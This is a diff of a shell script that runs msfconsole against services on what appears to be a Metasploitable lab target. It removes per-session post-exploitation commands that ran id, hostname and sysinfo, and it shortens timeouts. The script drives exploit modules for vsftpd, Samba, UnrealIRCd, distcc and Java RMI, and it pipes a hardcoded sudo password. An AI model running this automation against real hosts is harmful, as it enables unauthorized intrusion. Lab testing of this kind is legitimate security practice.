@@ -19,8 +19,6 @@ set CreateSession true
 run
 sleep 8
 sessions -l
-sessions -i 1 -c "id; hostname; uname -sr"
-sleep 4
 exit -y
 RC
 
@@ -34,8 +32,6 @@ set RPORT 21
 run
 sleep 20
 sessions -l
-sessions -i 1 -c "id; hostname; uname -sr"
-sleep 4
 exit -y
 RC
 
@@ -49,8 +45,6 @@ set RPORT 445
 run
 sleep 20
 sessions -l
-sessions -i 1 -c "id; hostname; uname -sr"
-sleep 4
 exit -y
 RC
 
@@ -64,8 +58,6 @@ set RPORT 6667
 run
 sleep 25
 sessions -l
-sessions -i 1 -c "id; hostname; uname -sr"
-sleep 4
 exit -y
 RC
 
@@ -79,8 +71,6 @@ set RPORT 3632
 run
 sleep 20
 sessions -l
-sessions -i 1 -c "id; hostname; uname -sr"
-sleep 4
 exit -y
 RC
 
@@ -94,14 +84,12 @@ set RPORT 1099
 run
 sleep 45
 sessions -l
-sessions -i 1 -c "getuid; sysinfo"
-sleep 5
 exit -y
 RC
 
 for m in ssh_login vsftpd samba unreal distcc java_rmi; do
   echo "=== 2.$m ==="
-  echo kali | sudo -S timeout 240 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
+  echo kali | sudo -S timeout 150 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
   grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module" "$D/$m.log" | tail -3
   grep -E "^(uid=|msfadmin|root|metasploitable)" "$D/$m.log" | head -2
